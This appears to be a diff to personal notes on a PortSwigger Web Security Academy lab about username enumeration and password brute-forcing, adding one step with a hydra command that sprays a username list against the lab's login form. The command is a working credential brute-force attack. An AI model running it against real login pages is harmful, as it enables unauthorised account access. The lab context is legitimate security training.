@@ -13,5 +13,10 @@
 - ***[Candidate passwords](https://portswigger.net/web-security/authentication/auth-lab-passwords)***
 
 ***To solve the lab, enumerate a valid username, brute-force this user's password, then access their account page.***
+    
+    1. 
+        ```sh
+        hydra -V -I -L usernames.txt -p meow uuid.web-security-academy.net https-post-form "/login:username=^USER^&password=meow:Invalid username" 
+        ```
 
 </details>
